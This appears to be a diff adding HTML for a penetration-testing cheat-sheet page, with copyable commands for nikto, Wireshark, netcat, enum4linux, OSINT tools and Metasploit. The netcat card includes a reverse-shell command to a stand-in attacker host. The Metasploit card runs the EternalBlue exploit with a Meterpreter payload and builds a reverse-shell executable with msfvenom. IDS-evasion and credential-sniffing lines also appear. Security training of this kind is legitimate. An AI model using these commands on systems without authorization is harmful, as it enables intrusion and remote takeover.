+<span class="cmd-line">nikto -h target.com -ssl</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// With auth &mdash; HTTP basic auth</span>
+<span class="cmd-line">nikto -h target.com -id admin:password</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// HTML report &mdash; Save HTML report</span>
+<span class="cmd-line">nikto -h target.com -o report.html -Format html</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Via Burp proxy &mdash; Route through Burp</span>
+<span class="cmd-line">nikto -h target.com -useproxy http://127.0.0.1:8080</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// IDS evasion &mdash; URL encoding to evade IDS</span>
+<span class="cmd-line">nikto -h target.com -evasion 1</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-h</td><td class="flag-desc"><b>Host</b> &mdash; Target hostname or IP</td></tr><tr><td class="flag-name">-p</td><td class="flag-desc"><b>Port</b> &mdash; Override default port</td></tr><tr><td class="flag-name">-ssl</td><td class="flag-desc"><b>SSL</b> &mdash; Force HTTPS mode</td></tr><tr><td class="flag-name">-id</td><td class="flag-desc"><b>Auth</b> &mdash; HTTP basic auth user:pass</td></tr><tr><td class="flag-name">-Format</td><td class="flag-desc"><b>Output format</b> &mdash; csv / html / txt / xml</td></tr><tr><td class="flag-name">-evasion</td><td class="flag-desc"><b>IDS bypass</b> &mdash; Encoding technique to avoid detection</td></tr><tr><td class="flag-name">-useproxy</td><td class="flag-desc"><b>Proxy</b> &mdash; Route through proxy (Burp)</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/sullo/nikto" target="_blank" rel="noopener noreferrer">https://github.com/sullo/nikto</a></li></ul>
+  </div>
+</div>
+</div>
+<div class="cat-section" data-cat="Network">
+  <div class="cat-header" style="background:linear-gradient(90deg,rgba(0,0,0,.35),transparent);border-left:3px solid #b060ff">
+    <span class="cat-icon">&#128225;</span>
+    <span class="cat-title" style="color:#b060ff">Network</span>
+    <span class="cat-count">3 tools</span>
+  </div>
+  <div class="tool-card" data-cat="Network" id="t12">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">12</div>
+    <div class="tool-info">
+      <div class="tool-name">Wireshark / tshark <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Network Protocol Analyzer)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Capture and inspect network traffic in real-time or from PCAP files. Essential for protocol analysis, credential sniffing, and traffic reconstruction.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install wireshark tshark</span><span class="install-pill">https://www.wireshark.org/download.html</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Capture on interface &mdash; Start live GUI capture</span>
+<span class="cmd-line">wireshark -i eth0</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Capture to file &mdash; Save packets to PCAP</span>
+<span class="cmd-line">wireshark -i eth0 -w capture.pcap</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// tshark capture &mdash; CLI capture mode</span>
+<span class="cmd-line">tshark -i eth0</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// tshark filter &mdash; Apply display filter</span>
+<span class="cmd-line">tshark -i eth0 -Y 'http.request'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Extract HTTP URIs &mdash; Pull all requested URIs</span>
+<span class="cmd-line">tshark -r cap.pcap -Y 'http' -T fields -e http.request.uri</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Extract credentials &mdash; Find HTTP basic auth</span>
+<span class="cmd-line">tshark -r cap.pcap -Y 'http.authbasic'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Follow TCP stream &mdash; Reconstruct full conversation</span>
+<span class="cmd-line">GUI: right-click packet &gt; Follow &gt; TCP Stream</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Filter by IP &mdash; Traffic to/from specific IP</span>
+<span class="cmd-line">tshark -i eth0 -Y 'ip.addr == 192.168.1.10'</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-i</td><td class="flag-desc"><b>Interface</b> &mdash; Network interface to capture on</td></tr><tr><td class="flag-name">-w</td><td class="flag-desc"><b>Write PCAP</b> &mdash; Save packets to file</td></tr><tr><td class="flag-name">-r</td><td class="flag-desc"><b>Read PCAP</b> &mdash; Load existing capture file</td></tr><tr><td class="flag-name">-Y</td><td class="flag-desc"><b>Display filter</b> &mdash; Wireshark filter expression</td></tr><tr><td class="flag-name">-T fields</td><td class="flag-desc"><b>Field output</b> &mdash; Output specific protocol fields</td></tr><tr><td class="flag-name">-e</td><td class="flag-desc"><b>Field name</b> &mdash; Field to extract in -T fields mode</td></tr><tr><td class="flag-name">-f</td><td class="flag-desc"><b>Capture filter</b> &mdash; BPF filter: -f 'port 80'</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://www.wireshark.org/docs/" target="_blank" rel="noopener noreferrer">https://www.wireshark.org/docs/</a></li><li><a href="https://wiki.wireshark.org/DisplayFilters" target="_blank" rel="noopener noreferrer">https://wiki.wireshark.org/DisplayFilters</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Network" id="t13">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">13</div>
+    <div class="tool-info">
+      <div class="tool-name">netcat (nc) <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(TCP/UDP Swiss Army Knife)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-both">Both</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Most versatile networking tool. Port scanning, banner grabbing, file transfer, reverse shells, bind shells, and network debugging.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install netcat-openbsd</span><span class="install-pill">(pre-installed on most Linux)</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Connect to port &mdash; Open TCP connection</span>
+<span class="cmd-line">nc 192.168.1.10 80</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Banner grab &mdash; -v = verbose, shows service banner</span>
+<span class="cmd-line">nc -v 192.168.1.10 22</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Port scan &mdash; -z = scan mode only, no data sent</span>
+<span class="cmd-line">nc -zv 192.168.1.10 1-1000</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Listen for shell &mdash; Start listener to catch reverse shell</span>
+<span class="cmd-line">nc -lvnp 4444</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Reverse shell (victim) &mdash; Victim connects back with shell</span>
+<span class="cmd-line">nc attacker.com 4444 -e /bin/bash</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// File transfer (receive) &mdash; Receive file on attacker</span>
+<span class="cmd-line">nc -lvnp 9999 &gt; received.file</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// File transfer (send) &mdash; Send file to listener</span>
+<span class="cmd-line">nc 192.168.1.10 9999 &lt; file.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// HTTP request &mdash; Manual HTTP request</span>
+<span class="cmd-line">echo -e 'GET / HTTP/1.0\r\n\r\n' | nc target.com 80</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-l</td><td class="flag-desc"><b>Listen</b> &mdash; Listen for incoming connections</td></tr><tr><td class="flag-name">-v</td><td class="flag-desc"><b>Verbose</b> &mdash; Show connection info</td></tr><tr><td class="flag-name">-n</td><td class="flag-desc"><b>No DNS</b> &mdash; Skip DNS resolution (faster)</td></tr><tr><td class="flag-name">-p</td><td class="flag-desc"><b>Port</b> &mdash; Local port to listen on</td></tr><tr><td class="flag-name">-z</td><td class="flag-desc"><b>Zero I/O</b> &mdash; Scan mode — just check if port is open</td></tr><tr><td class="flag-name">-u</td><td class="flag-desc"><b>UDP</b> &mdash; Use UDP instead of TCP</td></tr><tr><td class="flag-name">-e</td><td class="flag-desc"><b>Execute</b> &mdash; Execute program after connect (may be disabled)</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://linux.die.net/man/1/nc" target="_blank" rel="noopener noreferrer">https://linux.die.net/man/1/nc</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Network" id="t14">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">14</div>
+    <div class="tool-info">
+      <div class="tool-name">enum4linux <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(SMB/Windows Enumeration)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Enumerates users, groups, shares, and password policy from Windows/Samba systems via SMB ports 139/445.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install enum4linux</span><span class="install-pill">https://github.com/cddmp/enum4linux-ng  (newer version)</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// All checks &mdash; -a = run all enumeration</span>
+<span class="cmd-line">enum4linux -a 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Users only &mdash; Enumerate users via RPC</span>
+<span class="cmd-line">enum4linux -U 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Shares only &mdash; List SMB shares</span>
+<span class="cmd-line">enum4linux -S 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Password policy &mdash; Get account lockout policy</span>
+<span class="cmd-line">enum4linux -P 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// With credentials &mdash; Authenticated enumeration</span>
+<span class="cmd-line">enum4linux -u admin -p pass 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// enum4linux-ng &mdash; Modern version with better output</span>
+<span class="cmd-line">enum4linux-ng -A 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Nmap alternative &mdash; Via Nmap NSE</span>
+<span class="cmd-line">nmap --script smb-enum-users,smb-enum-shares -p 445 192.168.1.10</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-a</td><td class="flag-desc"><b>All checks</b> &mdash; Run all enumeration modules</td></tr><tr><td class="flag-name">-U</td><td class="flag-desc"><b>Users</b> &mdash; Enumerate users via RPC null session</td></tr><tr><td class="flag-name">-S</td><td class="flag-desc"><b>Shares</b> &mdash; List accessible SMB shares</td></tr><tr><td class="flag-name">-P</td><td class="flag-desc"><b>Password policy</b> &mdash; Extract account policy</td></tr><tr><td class="flag-name">-G</td><td class="flag-desc"><b>Groups</b> &mdash; Enumerate local groups</td></tr><tr><td class="flag-name">-u/-p</td><td class="flag-desc"><b>Credentials</b> &mdash; Authenticate before enumeration</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/cddmp/enum4linux-ng" target="_blank" rel="noopener noreferrer">https://github.com/cddmp/enum4linux-ng</a></li></ul>
+  </div>
+</div>
+</div>
+<div class="cat-section" data-cat="OSINT">
+  <div class="cat-header" style="background:linear-gradient(90deg,rgba(0,0,0,.35),transparent);border-left:3px solid #ffd700">
+    <span class="cat-icon">&#128065;</span>
+    <span class="cat-title" style="color:#ffd700">OSINT</span>
+    <span class="cat-count">3 tools</span>
+  </div>
+  <div class="tool-card" data-cat="OSINT" id="t15">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">15</div>
+    <div class="tool-info">
+      <div class="tool-name">theHarvester <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Email and Subdomain Harvester)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge b-osint">OSINT</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Gathers emails, subdomains, employee names from Google, Bing, LinkedIn, Shodan, crt.sh, Hunter.io and 20+ more sources.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install theharvester</span><span class="install-pill">git clone https://github.com/laramies/theHarvester &amp;&amp; pip3 install -r requirements/base.txt</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Google search &mdash; Search Google for emails/subdomains</span>
+<span class="cmd-line">theHarvester -d target.com -b google</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// All sources &mdash; Use every available source</span>
+<span class="cmd-line">theHarvester -d target.com -b all</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Limit results &mdash; Limit to 200 results</span>
+<span class="cmd-line">theHarvester -d target.com -b bing -l 200</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// LinkedIn names &mdash; Find employee names</span>
+<span class="cmd-line">theHarvester -d target.com -b linkedin</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Shodan results &mdash; Include Shodan data (needs API key)</span>
+<span class="cmd-line">theHarvester -d target.com -b shodan</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// HTML report &mdash; Save HTML and XML report</span>
+<span class="cmd-line">theHarvester -d target.com -b all -f report</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-d</td><td class="flag-desc"><b>Domain</b> &mdash; Target domain</td></tr><tr><td class="flag-name">-b</td><td class="flag-desc"><b>Source</b> &mdash; Data source: google/bing/linkedin/shodan/all</td></tr><tr><td class="flag-name">-l</td><td class="flag-desc"><b>Limit</b> &mdash; Max results per source</td></tr><tr><td class="flag-name">-f</td><td class="flag-desc"><b>Output file</b> &mdash; Save HTML/XML report (no extension)</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/laramies/theHarvester" target="_blank" rel="noopener noreferrer">https://github.com/laramies/theHarvester</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="OSINT" id="t16">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">16</div>
+    <div class="tool-info">
+      <div class="tool-name">Sherlock <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Username Cross-Platform Hunt)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge b-osint">OSINT</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Searches a username across 300+ social media and tech platforms. One username reveals all linked accounts instantly.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">pip3 install sherlock-project</span><span class="install-pill">git clone https://github.com/sherlock-project/sherlock</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Single username &mdash; Search all platforms</span>
+<span class="cmd-line">sherlock username</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Multiple usernames &mdash; Check multiple at once</span>
+<span class="cmd-line">sherlock user1 user2 user3</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Print found only &mdash; Only show platforms where found</span>
+<span class="cmd-line">sherlock username --print-found</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// CSV export &mdash; Save as CSV</span>
+<span class="cmd-line">sherlock username --csv</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// With timeout &mdash; Request timeout in seconds</span>
+<span class="cmd-line">sherlock username --timeout 10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Via Tor &mdash; Route through Tor network</span>
+<span class="cmd-line">sherlock username --tor</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">--print-found</td><td class="flag-desc"><b>Found only</b> &mdash; Output only confirmed accounts</td></tr><tr><td class="flag-name">--csv</td><td class="flag-desc"><b>CSV output</b> &mdash; Save to CSV file</td></tr><tr><td class="flag-name">--timeout</td><td class="flag-desc"><b>Timeout</b> &mdash; Per-request timeout seconds</td></tr><tr><td class="flag-name">--tor</td><td class="flag-desc"><b>Tor</b> &mdash; Route via Tor for anonymity</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/sherlock-project/sherlock" target="_blank" rel="noopener noreferrer">https://github.com/sherlock-project/sherlock</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="OSINT" id="t17">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">17</div>
+    <div class="tool-info">
+      <div class="tool-name">Recon-ng <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Web Recon Framework)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-passive">Passive</span>
+        <span class="badge b-osint">OSINT</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Modular OSINT framework. Modules for domain recon, email harvesting, breach lookup, contact discovery. Similar to Metasploit in structure.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install recon-ng</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Start &mdash; Launch the framework</span>
+<span class="cmd-line">recon-ng</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Create workspace &mdash; Separate environment per engagement</span>
+<span class="cmd-line">workspaces create target_name</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Add domain &mdash; Seed the database</span>
+<span class="cmd-line">db insert domains target.com</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Search modules &mdash; Find available modules</span>
+<span class="cmd-line">marketplace search</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Install module &mdash; Install from marketplace</span>
+<span class="cmd-line">marketplace install recon/domains-hosts/hackertarget</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Load module &mdash; Load installed module</span>
+<span class="cmd-line">modules load recon/domains-hosts/hackertarget</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Set target &mdash; Configure source</span>
+<span class="cmd-line">options set SOURCE target.com</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Run &mdash; Execute loaded module</span>
+<span class="cmd-line">run</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Show results &mdash; View discovered hosts</span>
+<span class="cmd-line">show hosts</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// HTML report &mdash; Generate HTML report</span>
+<span class="cmd-line">modules load reporting/html &amp;&amp; run</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">workspaces</td><td class="flag-desc"><b>Workspace</b> &mdash; Isolate recon per target</td></tr><tr><td class="flag-name">marketplace</td><td class="flag-desc"><b>Module store</b> &mdash; Online module repository</td></tr><tr><td class="flag-name">db insert</td><td class="flag-desc"><b>Seed DB</b> &mdash; Add known targets to DB</td></tr><tr><td class="flag-name">options set</td><td class="flag-desc"><b>Configure</b> &mdash; Set module parameters</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/lanmaster53/recon-ng" target="_blank" rel="noopener noreferrer">https://github.com/lanmaster53/recon-ng</a></li></ul>
+  </div>
+</div>
+</div>
+<div class="cat-section" data-cat="Exploitation">
+  <div class="cat-header" style="background:linear-gradient(90deg,rgba(0,0,0,.35),transparent);border-left:3px solid #ff3c78">
+    <span class="cat-icon">&#9889;</span>
+    <span class="cat-title" style="color:#ff3c78">Exploitation</span>
+    <span class="cat-count">3 tools</span>
+  </div>
+  <div class="tool-card" data-cat="Exploitation" id="t18">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">18</div>
+    <div class="tool-info">
+      <div class="tool-name">Metasploit Framework <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Exploitation Platform)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">World's most used penetration testing framework. Exploit modules, payloads, auxiliaries, and post-exploitation for every platform and service.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install metasploit-framework</span><span class="install-pill">https://metasploit.com/download</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Start console &mdash; Launch Metasploit</span>
+<span class="cmd-line">msfconsole</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Search exploits &mdash; Find Windows SMB exploits</span>
+<span class="cmd-line">search type:exploit platform:windows smb</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// EternalBlue &mdash; Load MS17-010 exploit</span>
+<span class="cmd-line">use exploit/windows/smb/ms17_010_eternalblue</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Show options &mdash; Display required settings</span>
+<span class="cmd-line">show options</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Set target &mdash; Set target host(s)</span>
+<span class="cmd-line">set RHOSTS 192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Set attacker IP &mdash; Your IP for reverse shell</span>
+<span class="cmd-line">set LHOST 192.168.1.5</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Set payload &mdash; Reverse Meterpreter payload</span>
+<span class="cmd-line">set PAYLOAD windows/x64/meterpreter/reverse_tcp</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Run &mdash; Execute exploit</span>
+<span class="cmd-line">run</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// DB + Nmap &mdash; Store Nmap results in MSF DB</span>
+<span class="cmd-line">db_nmap -sV 192.168.1.0/24</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// List sessions &mdash; List all active sessions</span>
+<span class="cmd-line">sessions -l</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Interact session &mdash; Open session 1</span>
+<span class="cmd-line">sessions -i 1</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Generate payload &mdash; Standalone payload</span>
+<span class="cmd-line">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f exe -o shell.exe</span>
+</div>
